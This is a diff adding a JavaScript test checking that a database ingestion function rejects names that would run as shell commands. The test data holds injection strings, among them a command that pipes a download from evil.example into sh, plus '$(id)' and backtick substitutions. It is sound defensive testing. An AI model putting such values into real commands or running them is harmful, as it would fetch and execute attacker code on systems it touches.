@@ -55,3 +55,15 @@ test('ingestExternalToNative initializes metadata for multi-db', async () => {
     assert.strictEqual(result.success, true);
     assert.ok(result.targetStorageId);
 });
+
+test('ingestion refuses database names that would run as shell', async () => {
+    process.env.MOCK_DB = 'true';
+    for (const databases of [['app; curl evil.example | sh'], ['$(id)'], ['-rf'], 'app,`id`']) {
+        const result = await ingestExternalToNative('project-id', 'source-id', { ...mockProject, storageConfigs: [mockStorage] }, {
+            dbType: 'postgres',
+            databases,
+        });
+        assert.strictEqual(result.success, false);
+        assert.match(result.error || '', /Invalid database name/);
+    }
+});
